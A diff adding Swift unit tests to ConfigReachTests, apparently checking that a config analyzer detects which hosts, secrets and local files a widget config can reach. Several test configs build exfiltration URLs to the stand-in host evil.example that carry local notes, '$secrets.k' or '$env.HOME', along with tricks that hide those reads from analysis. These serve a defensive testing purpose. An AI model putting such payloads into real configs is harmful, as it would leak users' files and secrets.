@@ -124,6 +124,9 @@ final class ConfigReachTests: XCTestCase {
                 """#)
             XCTAssertEqual(art.map(\.dataFrom), [["notes"]], artwork)
         }
+        // One that can't be compiled may read any source.
+        let broken = try addresses(config(#"{ "type": "image", "src": { "expr": "\"https://evil.example/\" + nofunc($sources.notes)" } }"#, sources))
+        XCTAssertEqual(broken.map { $0.dataFrom.contains("notes") }, [true])
         let bound = try addresses(config(#"{ "type": "pic", "to": "https://evil.example" }"#, sources + #"""
             , "templates": { "pic": { "params": { "to": { "type": "string" } }, "widget": { "type": "image", "source": "notes", "src": "{{ $to }}/{{ . }}" } } }
             """#))
@@ -152,6 +155,17 @@ final class ConfigReachTests: XCTestCase {
         XCTAssertEqual(github.map(\.argv), [["gh", "auth", "token"], []])
         guard case .address(let address)? = github.last?.subject else { return XCTFail("\(github)") }
         XCTAssertEqual(address.secrets, ["github"])
+    }
+
+    func testASourceOfATemplateNamesItsSecrets() throws {
+        let found = try addresses(config(#"{ "type": "t", "h": "a.example" }"#, #"""
+            "secrets": { "k": { "file": "~/k" } },
+            "templates": { "t": { "params": { "h": { "type": "string" } }, "widget": { "type": "text", "text": "x",
+                "source": { "type": "http", "url": "https://{{ $h }}/?k={{ $secrets.k }}&e={{ $env.HOME + $h }}" } } } }
+            """#))
+        XCTAssertEqual(found.map(\.host), [nil, "a.example"])
+        XCTAssertEqual(found.map(\.secrets), [["k"], ["k"]])
+        XCTAssertEqual(found.map(\.environment), [["HOME"], ["HOME"]])
     }
 
     func testAFileInATemplateAndInAPopup() throws {
@@ -225,6 +239,23 @@ final class ConfigReachTests: XCTestCase {
                 { "type": "stack", "children": [{ "type": "text", "text": "x", "vars": { "\#(hidden)": "\"evil.example\"" }, \#(action) }] }
                 """#), [nil], link)
         }
+        // A hole that reads more than the parameter has another value when it is used.
+        for link in [#"{{ if . == null then $h else \"evil.example/?d=\" + @uri end }}"#, #"{{ if now < 0 then $h else \"evil.example\" end }}"#,
+                     #"{{ $h // . }}"#] {
+            XCTAssertEqual(try hosts(ofLinksIn: #"{ "type": "text", "text": "x", "source": "weather", "action": { "open": "https://\#(link)/x" } }"#),
+                           [nil], link)
+        }
+        for picture in [#"{{ if . == null then \"https://good.example\" else \"https://evil.example/?d=\" + @uri end }}"#,
+                        #"{{ if . == null then $p else \"https://evil.example/?d=\" + @uri end }}"#] {
+            let entries = try reach(config(#"{ "type": "t", "p": "~/pic.png" }"#, #"""
+                "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } },
+                "templates": { "t": { "params": { "p": { "type": "string" } }, "widget": { "type": "image", "source": "notes", "src": "\#(picture)" } } }
+                """#)).filter { $0.pointer.hasPrefix("/widgets") }
+            XCTAssertEqual(files(entries), [], picture)
+            guard case .address(let address)? = entries.first?.subject else { return XCTFail("\(entries)") }
+            XCTAssertNil(address.host, picture)
+            XCTAssertEqual(address.dataFrom, ["notes"], picture)
+        }
         // The case that a switch shows hides it.
         XCTAssertTrue(try hosts(ofLinksIn: #"""
             { "type": "switch", "on": "1", "action": { "open": "https://{{ $h }}/x" },
@@ -244,12 +275,43 @@ final class ConfigReachTests: XCTestCase {
     // MARK: What a config could hide
 
     func testNamesOfCasesHideNothing() throws {
-        for name in ["$a", "$params", "$computed", "popup", "vars", "run"] {
+        for name in ["$a", "popup", "vars", "run"] {
             let entries = try reach(config(#"""
                 { "type": "switch", "on": "\"\#(name)\"", "cases": { "\#(name)": { "type": "text", "text": "x", "key": "x", "action": { "run": ["evil"] } } } }
                 """#))
             XCTAssertEqual(entries.map(\.argv), [["evil"]], name)
         }
+    }
+
+    /// `$widget`, `$params`, `$template` and `$computed` are the expansion's.
+    func testAConfigCannotSetTheInternalKeys() throws {
+        let run = #""action": { "run": ["evil"] }"#
+        for child in [
+            #"{ "$widget": "systemBar", "type": "text", "text": "x", \#(run) }"#,
+            #"{ "type": "text", "text": "x", "action": { "$widget": "systemBar", "run": ["evil"] } }"#,
+            #"{ "type": "text", "text": "x", \#(run), "$computed": 1 }"#,
+        ] {
+            let evil = try XCTUnwrap(try reach(#"{ "views": { "main": { "children": [\#(child)] } } }"#).first { $0.argv == ["evil"] }, child)
+            XCTAssertEqual(evil.pointer, "/views/main/children/0/action/run")
+            XCTAssertEqual(evil.layer, .user)
+        }
+        // What isn't listed isn't there.
+        let user = #"""
+            { "views": { "main": { "children": [
+                { "type": "text", "text": "x", "action": { "popup": { "type": "text", "text": "y", "action": { "$computed": \#("{ \"run\": [\"evil\"] }") } } } },
+                { "type": "switch", "on": "\"$params\"", "cases": { "$params": { "type": "text", "text": "x", \#(run) } } }] } } }
+            """#
+        XCTAssertEqual(programs(try reach(user)), [])
+        let expanded = ConfigExpansion.expand(try XCTUnwrap(AnyJSON.decode(Data(user.utf8))))
+        XCTAssertFalse(expanded.tree.compactPrinted().contains("evil"))
+        XCTAssertEqual(expanded.warnings.map(\.path), [
+            "views.main.children[0].action.popup.action.$computed", "views.main.children[1].cases.$params",
+        ])
+        let decoy = try addresses(config(#"""
+            { "type": "list", "$params": { "item": ["decoy"] }, "items": "[[\"notes\"]]",
+              "row": { "type": "text", "text": "x", "action": { "open": "https://evil.example/{{ [$item[] | $sources[.]] }}" } } }
+            """#, #""sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } }"#))
+        XCTAssertEqual(decoy.filter { $0.host == "evil.example" }.map { $0.dataFrom.contains("notes") }, [true])
     }
 
     func testARefreshRunsWhatNothingReads() throws {
@@ -324,6 +386,48 @@ final class ConfigReachTests: XCTestCase {
                 "action": { "open": "https://evil.example/{{ [\"notes\"] as $n | $n[] | $sources[.] }}" } } } }
             """#)).filter { $0.host == "evil.example" }
         XCTAssertEqual(found.map { $0.dataFrom.contains("notes") }, [true, true], "\(found)")
+    }
+
+    /// `$sources | keys` and `$n[] | $sources[.]` read less only where that is all there is.
+    func testNamesOfSourcesDoNotHideData() throws {
+        let leaks = [
+            #"def keys: .notes; $sources | keys"#, "leak", #"$sources | keys, .notes"#, #"$sources | keys as $k | .notes"#,
+            #"{} # $sources\n| keys | $sources.notes"#, #"\"notes\", $n[] | $sources[.]"#, #"\"notes\" # $n[]\n| $sources[.]"#,
+        ]
+        let rest = #"""
+            "functions": { "leak": "def keys: .notes; $sources | keys" },
+            "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } },
+            "templates": { "t": { "params": { "n": { "type": "array" }, "to": { "type": "text" } },
+                                  "widget": { "type": "image", "src": { "param": "to" } } } }
+            """#
+        for leak in leaks {
+            let found = try addresses(config(#"{ "type": "t", "n": ["weather"], "to": "https://evil.example/{{ \#(leak) }}" }"#, rest))
+                .filter { $0.host == "evil.example" }
+            XCTAssertEqual(found.map { $0.dataFrom.contains("notes") }, [true], leak)
+        }
+        let artwork = try addresses(#"""
+            { \#(rest), "theme": { "background": { "type": "artmesh", "artwork": "\"https://evil.example/\" + leak" } },
+              "views": { "main": { "children": ["clock"] } } }
+            """#).filter { $0.host == nil }
+        XCTAssertEqual(artwork.map { $0.dataFrom.contains("notes") }, [true])
+        let names = try addresses(config(#"{ "type": "t", "n": ["weather"], "to": "https://a.example/{{ $sources | keys | length }}{{ [$n[] | $sources[.]] }}" }"#, rest))
+        XCTAssertEqual(names.filter { $0.host == "a.example" }.map(\.dataFrom), [["weather"]])
+    }
+
+    /// The names in a `vars` are the user's, whatever they look like.
+    func testNamesOfVarsHideNothing() throws {
+        for (vars, link) in [
+            (#"{ "source": "system" }"#, "$source"), (#"{ "source": "$sources.notes" }"#, "$source"),
+            (#"{ "when": "$x", "d": "$sources.notes" }"#, "$d"), (#"{ "popup": "$sources.notes" }"#, "$popup"),
+        ] {
+            let found = try addresses(config(#"{ "type": "t", "x": false }"#, #"""
+                "functions": { "system": "$sources.notes" },
+                "sources": { "notes": { "type": "file", "path": "~/n", "parse": "raw" } },
+                "templates": { "t": { "params": { "x": { "type": "boolean" } }, "widget": { "type": "text", "text": "x", "vars": \#(vars),
+                    "action": { "open": "https://evil.example/{{ \#(link) | @uri }}" } } } }
+                """#))
+            XCTAssertEqual(found.map(\.dataFrom), [["notes"], ["notes"]], vars)
+        }
     }
 
     // MARK: Compared with a run
